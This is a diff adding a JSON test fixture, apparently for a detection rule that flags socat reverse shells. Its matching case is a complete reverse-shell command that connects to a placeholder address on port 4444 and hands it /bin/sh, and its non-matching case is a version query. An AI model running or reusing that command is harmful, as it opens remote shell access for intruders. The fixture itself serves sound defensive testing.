@@ -1,0 +1,11 @@
+{
+  "matching": {
+    "image": "/usr/bin/socat",
+    "cmdline": "socat TCP:198.51.100.10:4444 EXEC:/bin/sh,pty,stderr,setsid,sigint,sane"
+  },
+  "non_matching": {
+    "image": "/usr/bin/socat",
+    "cmdline": "socat -V",
+    "note": "Printing socat version without EXEC:/SYSTEM: must not trigger."
+  }
+}
